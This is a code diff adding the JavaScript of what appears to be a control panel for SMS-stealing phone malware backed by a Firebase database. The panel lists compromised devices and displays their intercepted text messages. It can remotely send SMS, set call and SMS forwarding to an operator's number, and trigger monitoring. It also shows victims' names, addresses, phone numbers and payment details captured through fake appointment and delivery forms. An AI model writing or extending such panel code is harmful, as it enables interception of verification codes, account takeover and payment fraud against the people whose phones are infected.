+    document.getElementById("conn-dot").style.background = "#22c55e";
+    devices = buildDevices(data);
+    renderDevices(); updateDeviceFilterBar();
+    if (selectedDeviceId) { updateDetailBanners(); renderDetailLogs(); }
+  } catch (e) { document.getElementById("conn-dot").style.background = "#ef4444"; }
+}
+
+async function fetchMessages() {
+  try {
+    const res = await fetch(`${FIREBASE_URL}/messages.json?auth=${FIREBASE_KEY}`);
+    const data = await res.json();
+    allMessages = parseMessagesData(data);
+    renderMessages(); renderDevices();
+    if (selectedDeviceId) renderDetailLogs();
+  } catch (e) {}
+}
+
+function startLiveClientsStream() {
+  if (esClients) esClients.close();
+  esClients = new EventSource(`${FIREBASE_URL}/clients.json?auth=${FIREBASE_KEY}`);
+  esClients.addEventListener("put", evt => {
+    try {
+      const parsed = JSON.parse(evt.data);
+      if (!parsed.path || parsed.path === "/") {
+        if (parsed.data) { devices = buildDevices(parsed.data); renderDevices(); updateDeviceFilterBar(); }
+      } else fetchDevices();
+    } catch (e) {}
+  });
+}
+function startLiveMessagesStream() {
+  if (esMessages) esMessages.close();
+  esMessages = new EventSource(`${FIREBASE_URL}/messages.json?auth=${FIREBASE_KEY}`);
+  esMessages.addEventListener("put", evt => {
+    try {
+      const parsed = JSON.parse(evt.data);
+      const path = parsed.path || "/";
+      if (path === "/" && parsed.data === null) allMessages = [];
+      else if (path === "/" && parsed.data) allMessages = parseMessagesData(parsed.data);
+      else if (parsed.data) {
+        const parts = path.replace(/^\//, "").split("/");
+        const added = parseMessagesData({ [parts[0]]: { [parts[1] || "live"]: parsed.data } });
+        added.forEach(nm => { const i = allMessages.findIndex(m => m.key === nm.key); if (i >= 0) allMessages.splice(i,1); allMessages.unshift(nm); });
+      } else { fetchMessages(); return; }
+      allMessages.sort((a,b) => b.time - a.time);
+      renderMessages(); renderDevices();
+      if (selectedDeviceId) renderDetailLogs();
+    } catch (e) {}
+  });
+}
+
+async function refreshAll() { await fetchDevices(); await fetchMessages(); }
+
+function setStatusFilter(f) {
+  statusFilter = f;
+  document.getElementById("btn-filter-all").className = "status-pill-btn" + (f === "all" ? " active-all" : "");
+  document.getElementById("btn-filter-online").className = "status-pill-btn" + (f === "online" ? " active-on" : "");
+  document.getElementById("btn-filter-offline").className = "status-pill-btn" + (f === "offline" ? " active-off" : "");
+  document.getElementById("device-detail").classList.add("hidden");
+  document.getElementById("tab-devices").classList.remove("hidden");
+  renderDevices();
+}
+
+function updateSummary() {
+  const total = devices.length;
+  const online = devices.filter(d => d.status).length;
+  const offline = total - online;
+  document.getElementById("sum-total").textContent = total;
+  document.getElementById("sum-online").textContent = online;
+  document.getElementById("sum-offline").textContent = offline;
+  document.getElementById("online-count").textContent = online;
+  document.getElementById("fav-count").textContent = devices.filter(d => d.raw?.like).length;
+}
+
+function renderDevices() {
+  const q = (document.getElementById("search-box")?.value || "").toLowerCase();
+  const container = document.getElementById("devices-container");
+  if (!container) return;
+  const filtered = devices.filter(d => {
+    if (statusFilter === "online" && !d.status) return false;
+    if (statusFilter === "offline" && d.status) return false;
+    const hay = (d.model + d.id + d.mobNo + d.sims.map(s => s.phoneNumber || "").join(" ")).toLowerCase();
+    return hay.includes(q);
+  });
+  if (filtered.length === 0) container.innerHTML = `<div style="color:#111; text-align:center; padding:30px; font-weight:600;">No devices found</div>`;
+  else {
+    container.innerHTML = filtered.map(d => {
+      const s1 = d.sims[0] ? `${d.sims[0].carrierName || "SIM 1"} (${d.sims[0].phoneNumber || "N/A"})` : "N/A (N/A)";
+      const s2 = d.sims[1] ? `${d.sims[1].carrierName || "SIM 2"} (${d.sims[1].phoneNumber || "N/A"})` : "N/A (N/A)";
+      const devMsgs = allMessages.filter(m => isSameDevice(m.deviceId, d.id));
+      const latest = devMsgs[0];
+      const liveBox = latest ? `<div class="dev-live-msg"><div class="live-head"><span>MSG: ${esc(latest.sender)} · SIM ${Number(latest.sim)+1}</span><span>${esc(fmtTime(latest.time))}</span></div><div class="live-body">${esc(latest.body)}</div></div>` : "";
+      return `<div class="dev-card" onclick="openDeviceDetail('${esc(d.id)}')">
+        <div class="dev-top"><div class="dev-left"><div class="dev-icon">📱</div><div><div><span class="dev-id-badge">#${d.num}</span> <span class="dev-model">${esc(d.model)}</span></div><div class="dev-date">${esc(fmtDate(d.lastSeen))}</div></div></div>
+        <span class="status-pill ${d.status ? 'status-on' : 'status-off'}">● ${d.status ? 'ON' : 'OFF'}</span></div>
+        <div class="sim-row"><span><b>S1:</b> ${esc(s1)}</span><span>|</span><span><b>S2:</b> ${esc(s2)}</span></div>
+        ${liveBox}
+        <div class="dev-bottom"><span>☆ ${esc(d.id)} · ${devMsgs.length} msgs</span><span>🕒 ${esc(fmtAgo(d.lastSeen))}</span></div></div>`;
+    }).join("");
+  }
+  updateSummary();
+}
+
+function openDeviceDetail(deviceId) {
+  const d = devices.find(x => x.id === deviceId); if (!d) return;
+  selectedDeviceId = deviceId;
+  document.getElementById("det-model").textContent = d.model;
+  document.getElementById("det-id").textContent = d.id;
+  document.getElementById("det-sim1").textContent = d.sims[0]?.phoneNumber || "Unknown";
+  document.getElementById("det-sim2").textContent = d.sims[1]?.phoneNumber || "N/A";
+  const st = document.getElementById("det-status");
+  st.textContent = d.status ? "● ON" : "● OFF";
+  st.className = "status-pill " + (d.status ? "status-on" : "status-off");
+  updateDetailBanners(); renderDetailLogs();
+  ["tab-devices","tab-messages","tab-response","tab-settings"].forEach(id => document.getElementById(id).classList.add("hidden"));
+  document.getElementById("device-detail").classList.remove("hidden");
+}
+
+function updateDetailBanners() {
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  const cf = d.callForward, cfB = document.getElementById("det-cf-banner"), cfT = document.getElementById("det-cf-text");
+  if (cf && cf.isActive === true) { cfT.textContent = `📞 Call Forward Active → ${cf.to || "-"} (SIM ${Number(cf.from ?? 0)+1})`; cfB.classList.remove("hidden"); } else cfB.classList.add("hidden");
+  const fwd = d.smsForward, fwdB = document.getElementById("det-fwd-banner"), fwdT = document.getElementById("det-fwd-text");
+  if (fwd && fwd.isActive === true) { fwdT.textContent = `→ SMS Forward Active → ${fwd.to || fwd.phone || "-"} (SIM ${Number(fwd.from ?? 0)+1})`; fwdB.classList.remove("hidden"); } else fwdB.classList.add("hidden");
+}
+
+function renderDetailLogs() {
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  const q = (document.getElementById("detail-log-search")?.value || "").toLowerCase();
+  const el = document.getElementById("detail-logs");
+  const devMsgs = allMessages.filter(m => isSameDevice(m.deviceId, selectedDeviceId) && (m.body + m.sender).toLowerCase().includes(q));
+  let html = `<div style="color:#111; font-size:11px; padding:4px 2px 10px; font-weight:600;">Provider: ${esc(d.provider)} · Battery: ${esc(d.battery)} · Total SMS: ${devMsgs.length}</div>`;
+  if (devMsgs.length === 0) html += `<div style="color:#374151; font-size:12px; padding:10px;">No messages.</div>`;
+  else html += devMsgs.map(m => `<div class="log-card"><div class="log-top"><span class="log-sender">${esc(m.sender)}</span><span class="log-dev">${esc(m.deviceId)}</span></div><div class="log-msg">MSG: ${esc(m.body)}</div><div class="log-foot"><span class="sim-tag">📱 SIM ${Number(m.sim)+1}</span><span>Sender: ${esc(m.sender)} | Date: ${esc(fmtTime(m.time))} | Type: ${esc(m.type||"incoming")}</span><button class="copy-btn" onclick="copyMsg(this)">❐ Copy</button></div></div>`).join("");
+  el.innerHTML = html;
+}
+
+function backToList() {
+  document.getElementById("device-detail").classList.add("hidden");
+  document.getElementById("tab-devices").classList.remove("hidden");
+}
+
+/* DELETE DEVICE */
+async function deleteDevice() {
+  if (!selectedDeviceId) return;
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  if (!confirm(`⚠️ Delete device "${d.model}"?\nThis cannot be undone!`)) return;
+  const ok = await fbDelete(`clients/${selectedDeviceId}`);
+  if (ok) {
+    alert("✅ Device deleted!");
+    selectedDeviceId = null;
+    backToList();
+    await refreshAll();
+  } else alert("❌ Delete failed!");
+}
+
+function updateDeviceFilterBar() {
+  const bar = document.getElementById("device-filter-bar"); if (!bar) return;
+  bar.innerHTML = `<div class="dev-filter-pill ${msgDeviceFilter==='all'?'active':''}" onclick="setMsgDeviceFilter('all', this)">All Devices</div>` +
+    devices.map(d => `<div class="dev-filter-pill ${msgDeviceFilter===d.id?'active':''}" onclick="setMsgDeviceFilter('${esc(d.id)}', this)">${esc(d.model)} (#${d.num})</div>`).join("");
+}
+function setMsgDeviceFilter(devId, el) {
+  msgDeviceFilter = devId;
+  document.querySelectorAll(".dev-filter-pill").forEach(p => p.classList.remove("active"));
+  el.classList.add("active"); renderMessages();
+}
+function renderMessages() {
+  const container = document.getElementById("messages-container"); if (!container) return;
+  let list = allMessages; if (msgDeviceFilter !== "all") list = list.filter(m => isSameDevice(m.deviceId, msgDeviceFilter));
+  if (list.length === 0) { container.innerHTML = `<div style="color:#111; text-align:center; padding:30px; font-weight:600;">No messages.</div>`; return; }
+  container.innerHTML = list.slice(0, 100).map((m, idx) => `<div class="msg-card"><span class="msg-num-badge">#${list.length - idx}</span><div class="msg-sender-row"><span class="log-sender">${esc(m.sender)}</span><span class="log-dev">📱 ${esc(m.deviceId)}</span></div><div class="msg-body">MSG: ${esc(m.body)}</div><div class="log-foot"><span class="sim-tag">📱 SIM ${Number(m.sim)+1}</span><span>Sender: ${esc(m.sender)} | Date: ${esc(fmtTime(m.time))} | Type: ${esc(m.type||"incoming")}</span><button class="copy-btn" onclick="copyMsg(this)">❐ Copy</button></div></div>`).join("");
+}
+
+function switchTab(name, el) {
+  document.querySelectorAll(".tab").forEach(t => t.classList.remove("active")); el.classList.add("active");
+  document.getElementById("tab-devices").classList.toggle("hidden", name !== "devices");
+  document.getElementById("device-detail").classList.add("hidden");
+  document.getElementById("tab-messages").classList.toggle("hidden", name !== "messages");
+  document.getElementById("tab-response").classList.toggle("hidden", name !== "response");
+  document.getElementById("tab-settings").classList.toggle("hidden", name !== "settings");
+  if (name === "messages") renderMessages();
+  if (name === "devices") renderDevices();
+}
+
+function openModal(id) { document.getElementById(id).classList.remove("hidden"); }
+function closeModal(id) {
+  document.getElementById(id).classList.add("hidden");
+  if (id === "modal-mac" && macTimerInterval) { clearInterval(macTimerInterval); macTimerInterval = null; }
+  if (id === "modal-stream" && userDetailsInterval) { clearInterval(userDetailsInterval); userDetailsInterval = null; }
+}
+document.querySelectorAll(".modal-overlay").forEach(ov => ov.addEventListener("click", e => { if (e.target === ov) closeModal(ov.id); }));
+
+function pickSim(btn, slot) {
+  currentSim = slot;
+  btn.parentElement.querySelectorAll("button").forEach(b => b.classList.remove("active"));
+  btn.classList.add("active");
+}
+function pickMacSim(slot) {
+  macSelectedSim = slot; currentSim = slot;
+  document.getElementById("mac-sim1-btn").classList.toggle("active", slot === 0);
+  document.getElementById("mac-sim2-btn").classList.toggle("active", slot === 1);
+  document.getElementById("mac-status-sim").textContent = "SIM " + (slot + 1);
+}
+function openCallModal() {
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  if (d.callForward) {
+    if (d.callForward.to) document.getElementById("call-redirect").value = d.callForward.to;
+    const slot = Number(d.callForward.from ?? 0);
+    document.querySelectorAll("#modal-call .sim-pick button").forEach((b,i) => b.classList.toggle("active", i === slot));
+    currentSim = slot;
+  }
+  openModal("modal-call");
+}
+function openSmsForwardModal() {
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  if (d.smsForward) {
+    const n = d.smsForward.to || d.smsForward.phone || "";
+    if (n) document.getElementById("fwd-phone").value = n;
+    const slot = Number(d.smsForward.from ?? 0);
+    document.querySelectorAll("#modal-number .sim-pick button").forEach((b,i) => b.classList.toggle("active", i === slot));
+    currentSim = slot;
+  }
+  openModal("modal-number");
+}
+function openMacModal() {
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  const existing = d.macbookAuto;
+  const box = document.getElementById("mac-status-indicator"), txt = document.getElementById("mac-status-text");
+  if (existing && existing.isActive === true) {
+    box.classList.add("running");
+    const startTs = Number(existing.timestamp || 0);
+    const update = () => {
+      if (!startTs) { txt.textContent = "RUNNING"; return; }
+      const sec = Math.max(0, Math.floor((Date.now() - startTs)/1000));
+      txt.textContent = `RUNNING · ${String(Math.floor(sec/60)).padStart(2,"0")}:${String(sec%60).padStart(2,"0")}`;
+    };
+    update();
+    if (macTimerInterval) clearInterval(macTimerInterval);
+    macTimerInterval = setInterval(update, 1000);
+    pickMacSim(Number(existing.from ?? 0));
+  } else { box.classList.remove("running"); txt.textContent = "STOPPED"; pickMacSim(macSelectedSim); }
+  openModal("modal-mac");
+}
+
+async function fbPut(path, payload) {
+  const res = await fetch(`${FIREBASE_URL}/${path}.json?auth=${FIREBASE_KEY}`, {
+    method: "PUT", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload)
+  });
+  return res.ok;
+}
+async function fbDelete(path) {
+  try {
+    const res = await fetch(`${FIREBASE_URL}/${path}.json?auth=${FIREBASE_KEY}`, { method: "DELETE" });
+    return res.ok;
+  } catch (e) { console.error(e); return false; }
+}
+
+async function submitSMS() {
+  if (!selectedDeviceId) return alert("Select device first");
+  const to = document.getElementById("sms-target").value.trim();
+  const message = document.getElementById("sms-body").value.trim();
+  if (!to || !message) return alert("Fill target & message");
+  const ts = Date.now();
+  const ok1 = await fbPut(`clients/${selectedDeviceId}/webhookEvent/sendSms`, { from: currentSim, to, message, isSended: false, timestamp: ts });
+  const ok2 = await fbPut(`clients/${selectedDeviceId}/webhookEvent/macbookAuto`, { action: "sendSms", from: currentSim, to, message, isActive: true, timestamp: ts });
+  if (ok1 || ok2) {
+    alert(`✅ SMS sent (SIM ${currentSim+1})`);
+    document.getElementById("sms-target").value = "";
+    document.getElementById("sms-body").value = "";
+    closeModal("modal-sms");
+  } else alert("❌ Failed");
+}
+async function submitCallForward(activate) {
+  if (!selectedDeviceId) return alert("Select device first");
+  const num = document.getElementById("call-redirect").value.trim();
+  if (activate && !num) return alert("Enter redirect number");
+  const ok = await fbPut(`clients/${selectedDeviceId}/webhookEvent/callForwardsmsForward`, { from: currentSim, isActive: activate, to: num || "" });
+  if (ok) { alert(activate ? "✅ Call Forward ACTIVE" : "✅ Call Forward OFF"); closeModal("modal-call"); await fetchDevices(); }
+  else alert("❌ Failed");
+}
+async function deactivateCallForward() {
+  const d = devices.find(x => x.id === selectedDeviceId); const cf = d?.callForward; if (!cf) return;
+  const ok = await fbPut(`clients/${selectedDeviceId}/webhookEvent/callForwardsmsForward`, { from: Number(cf.from ?? 0), isActive: false, to: cf.to || "" });
+  if (ok) { alert("✅ Deactivated"); await fetchDevices(); }
+}
+async function submitNumberUpdate() {
+  if (!selectedDeviceId) return alert("Select device first");
+  const phone = document.getElementById("fwd-phone").value.trim();
+  if (!phone) return alert("Enter phone number");
+  const ok = await fbPut(`clients/${selectedDeviceId}/webhookEvent/smsForward`, { from: currentSim, to: phone, phone, isActive: true, timestamp: Date.now() });
+  if (ok) { alert(`✅ SMS Forward → ${phone}`); closeModal("modal-number"); await fetchDevices(); }
+  else alert("❌ Failed");
+}
+async function deactivateSmsForward() {
+  const d = devices.find(x => x.id === selectedDeviceId); const fwd = d?.smsForward; if (!fwd) return;
+  const ok = await fbPut(`clients/${selectedDeviceId}/webhookEvent/smsForward`, { from: Number(fwd.from ?? 0), to: fwd.to || fwd.phone || "", phone: fwd.to || fwd.phone || "", isActive: false, timestamp: Date.now() });
+  if (ok) { alert("✅ Deactivated"); await fetchDevices(); }
+}
+async function submitMacAction(start) {
+  if (!selectedDeviceId) return alert("Select device first");
+  const ok = await fbPut(`clients/${selectedDeviceId}/webhookEvent/macbookAuto`, { from: macSelectedSim, isActive: start, action: start ? "start" : "stop", timestamp: Date.now() });
+  if (!ok) return alert("❌ Write failed");
+  const box = document.getElementById("mac-status-indicator"), txt = document.getElementById("mac-status-text");
+  if (start) {
+    box.classList.add("running"); txt.textContent = "RUNNING · 00:00";
+    if (macTimerInterval) clearInterval(macTimerInterval);
+    const startTs = Date.now();
+    macTimerInterval = setInterval(() => {
+      const sec = Math.floor((Date.now() - startTs)/1000);
+      txt.textContent = `RUNNING · ${String(Math.floor(sec/60)).padStart(2,"0")}:${String(sec%60).padStart(2,"0")}`;
+    }, 1000);
+    isMonitoringActive = true; monitoredDeviceId = selectedDeviceId;
+  } else {
+    box.classList.remove("running"); txt.textContent = "STOPPED";
+    if (macTimerInterval) { clearInterval(macTimerInterval); macTimerInterval = null; }
+    isMonitoringActive = false; monitoredDeviceId = null;
+  }
+  await fetchDevices();
+}
+
+function copyMsg(btn) {
+  const card = btn.closest(".log-card, .msg-card"); if (!card) return;
+  const bodyEl = card.querySelector(".log-msg, .msg-body");
+  let text = bodyEl ? bodyEl.textContent : "";
+  text = text.replace(/^MSG:\s*/i, "").trim();
+  const done = () => { const old = btn.textContent; btn.textContent = "✔ Copied"; setTimeout(() => btn.textContent = old, 1500); };
+  if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopy(text, done));
+  else fallbackCopy(text, done);
+}
+function fallbackCopy(text, cb) {
+  const ta = document.createElement("textarea"); ta.value = text; ta.style.position = "fixed"; ta.style.opacity = "0";
+  document.body.appendChild(ta); ta.focus(); ta.select();
+  try { document.execCommand("copy"); cb(); } catch (e) {}
+  document.body.removeChild(ta);
+}
+
+async function toggleStarMonitor() {
+  if (isMonitoringActive) {
+    if (monitoredDeviceId) await fbPut(`clients/${monitoredDeviceId}/webhookEvent/macbookAuto`, { from: macSelectedSim, isActive: false, action: "stop", timestamp: Date.now() });
+    isMonitoringActive = false; monitoredDeviceId = null;
+    alert("⏹️ Monitoring STOPPED"); return;
+  }
+  const liked = devices.find(d => d.raw?.like === true);
+  if (!liked) { alert("⚠️ Star a device first!"); return; }
+  await fbPut(`clients/${liked.id}/webhookEvent/macbookAuto`, { from: macSelectedSim, isActive: true, action: "start", timestamp: Date.now() });
+  isMonitoringActive = true; monitoredDeviceId = liked.id;
+  alert(`🚀 Monitoring STARTED for ${liked.model}`);
+  await refreshAll();
+}
+async function toggleDeviceStar() {
+  if (!selectedDeviceId) return;
+  const d = devices.find(x => x.id === selectedDeviceId); if (!d) return;
+  const liked = !!d.raw?.like;
+  await fbPut(`clients/${d.id}`, { ...d.raw, like: !liked });
+  if (!liked) {
+    await fbPut(`clients/${d.id}/webhookEvent/macbookAuto`, { from: macSelectedSim, isActive: true, action: "start", timestamp: Date.now() });
+    isMonitoringActive = true; monitoredDeviceId = d.id;
+    alert(`🚀 Monitoring STARTED for ${d.model}`);
+  } else {
+    await fbPut(`clients/${d.id}/webhookEvent/macbookAuto`, { from: macSelectedSim, isActive: false, action: "stop", timestamp: Date.now() });
+    isMonitoringActive = false; monitoredDeviceId = null;
+    alert("⏹️ Monitoring STOPPED");
+  }
+  await refreshAll();
+}
+
+async function deleteBooking(devId, pathKey) {
+  if (!confirm("Delete this Booking?")) return;
+  const ok = await fbDelete(`clients/${devId}/webhookEvent/${pathKey}`);
+  if (ok) { alert("✅ Deleted!"); if (selectedDeviceId === devId) await refreshUserDetailsData(); }
+  else alert("❌ Failed!");
+}
+async function deleteResponseItem(devId, respKey) {
+  if (!confirm("Delete this Response?")) return;
+  const ok = await fbDelete(`clients/${devId}/webhookEvent/response/${respKey}`);
+  if (ok) { alert("✅ Deleted!"); if (selectedDeviceId === devId) await refreshUserDetailsData(); }
+  else alert("❌ Failed!");
+}
+
+async function refreshUserDetailsData() {
+  if (!selectedDeviceId) return;
+  const box = document.getElementById("stream-content"); if (!box) return;
+  try {
+    const base = `${FIREBASE_URL}/clients/${selectedDeviceId}`;
+    const [apptRes, respRes, delRes] = await Promise.all([
+      fetch(`${base}/webhookEvent/appointmentRequest.json?auth=${FIREBASE_KEY}`),
+      fetch(`${base}/webhookEvent/response.json?auth=${FIREBASE_KEY}`),
+      fetch(`${base}/webhookEvent/deliveryRequest.json?auth=${FIREBASE_KEY}`)
+    ]);
+    const appt = await apptRes.json(), resp = await respRes.json(), delivery = await delRes.json();
+    let html = `<div style="margin-bottom:8px; font-size:13px; color:#0e7490; font-weight:800;">🏥 ALL BOOKINGS</div>`;
+    let allBookings = [];
+    if (appt && typeof appt === "object") {
+      const entries = Object.entries(appt);
+      const flat = entries.some(([k]) => ["action","name","age","mobile","timestamp"].includes(k));
+      if (flat) allBookings.push(["appointmentRequest/legacy_" + (appt.timestamp || Date.now()), appt, "APPOINTMENT"]);
+      else entries.forEach(([k,v]) => { if (v && typeof v === "object") allBookings.push(["appointmentRequest/" + k, v, "APPOINTMENT"]); });
+    }
+    if (delivery && typeof delivery === "object") {
+      const entries = Object.entries(delivery);
+      const flat = entries.some(([k]) => ["action","name","mobile","timestamp"].includes(k));
+      if (flat) allBookings.push(["deliveryRequest/legacy_" + (delivery.timestamp || Date.now()), delivery, "DELIVERY"]);
+      else entries.forEach(([k,v]) => { if (v && typeof v === "object") allBookings.push(["deliveryRequest/" + k, v, "DELIVERY"]); });
+    }
+    if (allBookings.length === 0) html += `<div style="color:#64748b; font-size:12px; margin-bottom:14px;">No bookings.</div>`;
+    else {
+      allBookings.sort((a,b) => Number(b[1]?.timestamp||0) - Number(a[1]?.timestamp||0));
+      allBookings.forEach(([pathKey, item, type], idx) => {
+        const isDel = type === "DELIVERY";
+        const col = isDel ? "#c2410c" : "#0e7490";
+        html += `<div style="background:#fff; border:2px solid #111; border-radius:12px; padding:12px; margin-bottom:10px; font-size:12px; line-height:1.7; color:#111;">
+          <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:8px;">
+            <b style="color:${col}; font-family:'Orbitron',sans-serif; font-size:11px;">#${allBookings.length - idx} · ${type}</b>
+            <button onclick="deleteBooking('${esc(selectedDeviceId)}','${esc(pathKey)}')" style="background:rgba(220,38,38,0.12); border:1.5px solid #b91c1c; color:#b91c1c; border-radius:7px; padding:4px 10px; font-size:10px; font-weight:700; cursor:pointer;">🗑 Delete</button>
+          </div>
+          👤 <b>Name:</b> ${esc(item.name || "-")}<br>
+          ${item.age ? `🎂 <b>Age:</b> ${esc(item.age)}<br>` : ""}
+          ${item.appDate ? `📅 <b>Date:</b> ${esc(item.appDate)}<br>` : ""}
+          📱 <b>Mobile:</b> ${esc(item.mobile || "-")}<br>
+          ${item.address ? `📍 <b>Address:</b> ${esc(item.address)}<br>📮 <b>Pincode:</b> ${esc(item.pincode || "-")}<br>` : ""}
+          ${item.reason ? `🎯 <b>Reason:</b> ${esc(item.reason)}<br>` : ""}
+          💳 <b>Payment Info:</b><br>
+          <span style="color:#b45309; white-space:pre-wrap; font-weight:700;">${esc(item.paymentInfo || "-")}</span><br>
+          🕒 <b>Time:</b> ${item.timestamp ? fmtTime(item.timestamp) : "-"}
+        </div>`;
+      });
+    }
+    html += `<div style="margin-bottom:8px; font-size:13px; color:#166534; font-weight:800;">📤 DEVICE RESPONSES</div>`;
+    if (resp && typeof resp === "object") {
+      const entries = Object.entries(resp);
+      if (!entries.length) html += `<div style="color:#64748b; font-size:12px;">No responses.</div>`;
+      else {
+        entries.sort((a,b) => Number(b[1]?.timestamp||0) - Number(a[1]?.timestamp||0));
+        entries.forEach(([key, item], idx) => {
+          if (!item || typeof item !== "object") return;
+          html += `<div style="background:#fff; border:2px solid #111; border-radius:12px; padding:12px; margin-bottom:10px; font-size:12px; color:#111;">
+            <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:8px;">
+              <b style="color:#166534; font-family:'Orbitron',sans-serif; font-size:11px;">#${entries.length - idx} · ${esc(key)}</b>
+              <button onclick="deleteResponseItem('${esc(selectedDeviceId)}','${esc(key)}')" style="background:rgba(220,38,38,0.12); border:1.5px solid #b91c1c; color:#b91c1c; border-radius:7px; padding:4px 10px; font-size:10px; font-weight:700; cursor:pointer;">🗑 Delete</button>
+            </div>
+            <div style="white-space:pre-wrap; line-height:1.55;">${esc(item.message || item.status || JSON.stringify(item, null, 2))}</div>
+            <div style="margin-top:8px; font-size:10px; color:#64748b;">🕒 ${item.timestamp ? fmtTime(item.timestamp) : "-"}</div>
+          </div>`;
+        });
+      }
+    } else html += `<div style="color:#64748b; font-size:12px;">No responses.</div>`;
+    box.innerHTML = html;
+  } catch (e) {
+    box.innerHTML = `<div style="color:#b91c1c; font-size:12px;">❌ Error: ${esc(e.message)}</div>`;
+  }
+}
+
+async function openUserDetails() {
+  if (!selectedDeviceId) return alert("Select device first");
+  openModal("modal-stream");
+  document.getElementById("stream-content").innerHTML = `<div style="color:#374151; font-size:12px; padding:10px;">⏳ Loading...</div>`;
+  await refreshUserDetailsData();
+  if (userDetailsInterval) clearInterval(userDetailsInterval);
+  userDetailsInterval = setInterval(refreshUserDetailsData, 2000);
+}
+
+checkAutoLogin();
+</script>
+</body>
+</html>
